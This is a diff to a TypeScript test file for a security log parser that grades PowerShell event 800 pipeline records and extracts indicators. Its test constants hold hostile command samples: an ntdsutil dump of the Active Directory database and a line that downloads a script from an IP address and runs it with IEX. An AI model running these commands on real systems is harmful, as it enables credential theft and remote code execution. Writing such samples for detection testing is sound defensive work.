@@ -129,7 +129,7 @@ interface Run {
   sid?: string;
   minute: number;
 }
-type Parsed = { events: SiemEvent[] };
+type Parsed = { events: SiemEvent[]; iocs: { type: string; value: string }[] };
 const at = (minute: number): string => new Date(Date.UTC(2026, 0, 10, 8, minute)).toISOString();
 
 const evtxXml = (runs: Run[]): Parsed =>
@@ -366,12 +366,19 @@ describe("pipeline records of the older log (event 800)", () => {
     user: string;
     minute: number;
     command?: string;
+    details?: string;
   }
-  const parts = ({ user, command = "Get-Date" }: Ran): string[] => [
+  const DETAILS = `CommandInvocation(Get-Date): "Get-Date"\r\n\tUserId=CORP\\forged`;
+  const parts = ({ user, command = "Get-Date", details = DETAILS }: Ran): string[] => [
     command,
     engineContext(user),
-    `CommandInvocation(Get-Date): "Get-Date"\r\n\tUserId=CORP\\forged`,
+    details,
   ];
+  // The message Windows renders from the same three elements; a Velociraptor row carries it.
+  const message = (r: Ran): string => {
+    const [command, context, details] = parts(r);
+    return `Pipeline execution details for command line: ${command}. \r\n\r\nContext Information: \r\n${context} \r\n\r\nDetails: \r\n${details}`;
+  };
   const text = (s: string): string => s.replace(/&/g, "&amp;").replace(/</g, "&lt;").replace(/"/g, "&quot;");
 
   const xml = (runs: Ran[]): Parsed =>
@@ -446,6 +453,7 @@ describe("pipeline records of the older log (event 800)", () => {
             TimeCreated: { SystemTime: Date.parse(at(r.minute)) / 1000 },
           },
           EventData: { Data: parts(r) },
+          Message: message(r),
         })),
       ),
     );
@@ -460,6 +468,7 @@ describe("pipeline records of the older log (event 800)", () => {
           EventID: 800,
           UserSID: null,
           EventData: { Data: parts(r) },
+          Message: message(r),
         })),
       ),
       { artifact: "DetectRaptor.Windows.Detection.Evtx" },
@@ -487,6 +496,121 @@ describe("pipeline records of the older log (event 800)", () => {
       for (const e of parse([{ user: "", minute: 0, command: forged }]).events)
         expect(e.canonical?.account).toBeUndefined();
     });
+
+    // #4252: the command stood in no row, and different commands were one counted row.
+    it("shows each command on its own row, graded as the same command in a script block", () => {
+      const user = "CORP\\demo-a";
+      const { events, iocs } = parse([
+        { user, minute: 0 },
+        { user, minute: 1, command: DUMP, details: invoked("ntdsutil.exe") },
+        { user, minute: 2 },
+        { user, minute: 3, command: DOWNLOAD, details: invoked("Invoke-WebRequest") },
+      ]);
+      const row = (command: string) => events.filter((e) => e.description.includes(`CommandLine=${command}`));
+      expect(events).toHaveLength(3);
+      expect(row("Get-Date").map((e) => e.count)).toEqual([2]);
+      for (const e of events) expect(e.description).toContain("Pipeline execution details (EID 800)");
+      expect(correlateEvents(events.map(stored))).toHaveLength(3);
+
+      const [dump] = row(DUMP);
+      expect(dump.severity).toBe("High");
+      expect(dump.mitreTechniques).toEqual(
+        expect.arrayContaining(scriptBlock(DUMP).events[0].mitreTechniques),
+      );
+      const [download] = row(DOWNLOAD);
+      expect(["Medium", "High"]).toContain(download.severity);
+      expect(iocs.map((i) => i.value)).toEqual(
+        expect.arrayContaining(["http://203.0.113.9/a.ps1", "203.0.113.9"]),
+      );
+    });
+
+    it("keeps two long commands apart that differ only at the end", () => {
+      const long = `Write-Output ${"a".repeat(450)}`;
+      const user = "CORP\\demo-a";
+      const run = (minute: number, end: string) => ({ user, minute, command: `${long} ${end}` });
+      expect(parse([run(0, "one"), run(1, "two"), run(2, "one")]).events.map((e) => e.count ?? 1)).toEqual([
+        2, 1,
+      ]);
+    });
+  });
+
+  const DUMP = 'ntdsutil "ac i ntds" "ifm" "create full C:\\Temp\\demo" q q';
+  const DOWNLOAD = "Invoke-WebRequest http://203.0.113.9/a.ps1 -OutFile a.ps1; IEX (gc a.ps1 -Raw)";
+  const invoked = (name: string): string => `CommandInvocation(${name}): "${name}"`;
+  const scriptBlock = (script: string) =>
+    parseSiemExport(
+      JSON.stringify([
+        {
+          "@timestamp": at(0),
+          winlog: {
+            channel: PS_OP,
+            event_id: 4104,
+            computer_name: HOST,
+            event_data: { ScriptBlockText: script },
+          },
+        },
+      ]),
+    );
+  const only = ({ events }: Parsed): SiemEvent => {
+    expect(events).toHaveLength(1);
+    return events[0];
+  };
+
+  it.each([
+    ["a credential dump", DUMP],
+    ["a download", DOWNLOAD],
+    ["a harmless command", "Get-Date"],
+  ])("has the grade, techniques and indicators of the script block: %s", (_label, command) => {
+    const details = "";
+    const pipeline = winlogbeat800([{ user: "CORP\\demo-a", minute: 0, command, details }]);
+    const block = scriptBlock(command);
+    expect([pipeline.events[0].severity, pipeline.events[0].mitreTechniques]).toEqual([
+      block.events[0].severity,
+      block.events[0].mitreTechniques,
+    ]);
+    const values = (r: Parsed) => r.iocs.map((i) => `${i.type}:${i.value}`).sort();
+    expect(values(pipeline)).toEqual(values(block));
+  });
+
+  it("grades what only the details show, as the newer log's pipeline record does", () => {
+    const details = [
+      invoked("Add-Type"),
+      'ParameterBinding(Add-Type): name="TypeDefinition"; value="[DllImport("advapi32.dll")] static extern bool',
+      'AdjustTokenPrivileges(IntPtr h, bool d, ref TokPriv1Luid n, int l, IntPtr p, IntPtr r);"',
+    ].join("\r\n");
+    const e = only(winlogbeat800([{ user: "", minute: 0, command: 'Add-Type -TypeDefinition @"', details }]));
+    const newer = only(
+      parseSiemExport(
+        JSON.stringify([
+          {
+            "@timestamp": at(0),
+            winlog: { channel: PS_OP, event_id: 4103, computer_name: HOST, event_data: { Payload: details } },
+          },
+        ]),
+      ),
+    );
+    expect(newer.severity).not.toBe("Info");
+    expect([e.severity, e.mitreTechniques]).toEqual([newer.severity, newer.mitreTechniques]);
+  });
+
+  it("grades the command and the details as two texts, never across the join", () => {
+    const command = "Write-Output (New-Object Net.WebClient)";
+    const alone = only(winlogbeat800([{ user: "", minute: 0, command, details: "" }]));
+    const both = only(winlogbeat800([{ user: "", minute: 0, command, details: invoked("Write-Output") }]));
+    expect([both.severity, both.mitreTechniques]).toEqual([alone.severity, alone.mitreTechniques]);
+  });
+
+  it("keeps the text of a record that has only its message", () => {
+    const r = { user: "CORP\\demo-a", minute: 0 };
+    const rec = {
+      "@timestamp": at(0),
+      message: message(r),
+      winlog: { channel: OLD, event_id: 800, computer_name: HOST },
+    };
+    const e = only(parseSiemExport(JSON.stringify([rec])));
+    expect(e.description).toBe(
+      `Windows PowerShell Pipeline execution details for command line: Get-Date. (EID 800) @ ${HOST}`,
+    );
   });
 
   it("counts a repeat by one account on one row, and changes nothing but the account", () => {
